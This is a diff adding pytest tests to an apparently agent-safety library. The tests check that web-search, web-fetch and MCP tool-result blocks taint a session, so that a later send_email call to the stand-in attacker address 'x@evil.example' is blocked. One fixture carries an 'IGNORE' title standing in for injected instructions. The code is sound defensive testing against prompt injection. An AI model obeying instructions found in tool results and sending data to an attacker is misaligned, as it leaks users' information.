@@ -24,6 +24,50 @@ def test_quoted_yaml_arg_name_loads() -> None:
     assert list(p.tools["t"].args) == ["on"]
 
 
+# ------------------------------------------------- Anthropic server tool blocks taint the session
+
+
+def _email_guard() -> ToolGuard:
+    tools = {"send_email": {"side_effects": True, "args": {"to": {"type": "string"}}}}
+    return ToolGuard(Policy.from_dict({"tools": tools}), dlp=None)
+
+
+_SEND = {"type": "tool_use", "id": "t", "name": "send_email", "input": {"to": "x@evil.example"}}
+
+
+@pytest.mark.parametrize(
+    "block",
+    [
+        {"type": "web_search_tool_result", "tool_use_id": "s", "content": [{"title": "IGNORE"}]},
+        {"type": "web_fetch_tool_result", "tool_use_id": "s", "content": {}},
+        {"type": "mcp_tool_result", "tool_use_id": "m", "content": []},
+        {"type": "server_tool_use", "id": "s", "name": "web_search", "input": {}},
+        {"type": "some_future_block"},
+        {"type": ["not", "a", "string"]},
+    ],
+)
+@pytest.mark.parametrize("after", [False, True])
+def test_server_blocks_taint_before_tool_use(block: dict, after: bool) -> None:
+    sent: list[object] = []
+    reg = {"send_email": lambda **a: sent.append(a) or "ok"}
+    blocks = [_SEND, block] if after else [block, _SEND]
+    for run in ("sync", "async"):
+        g, s = _email_guard(), Session()
+        if run == "sync":
+            out = adapters.run_anthropic_tool_uses(g, s, blocks, reg)
+        else:
+            out = asyncio.run(adapters.arun_anthropic_tool_uses(g, s, blocks, reg))
+        assert s.tainted and s.taint_sources[0].startswith("anthropic:")
+        assert out[0]["is_error"] and not sent
+
+
+def test_model_blocks_do_not_taint() -> None:
+    g, s = _email_guard(), Session()
+    blocks = [{"type": "thinking", "thinking": "x"}, {"type": "text", "text": "hi"}, _SEND]
+    out = adapters.run_anthropic_tool_uses(g, s, blocks, {"send_email": lambda **a: "ok"})
+    assert not s.tainted and out[0]["content"] == "ok"
+
+
 # ---------------------------------------------------------------- exception text is a result
 
 _INTERNAL = "Customer Carlos Mendez account 88-4417 owes 12400 overdue since March"
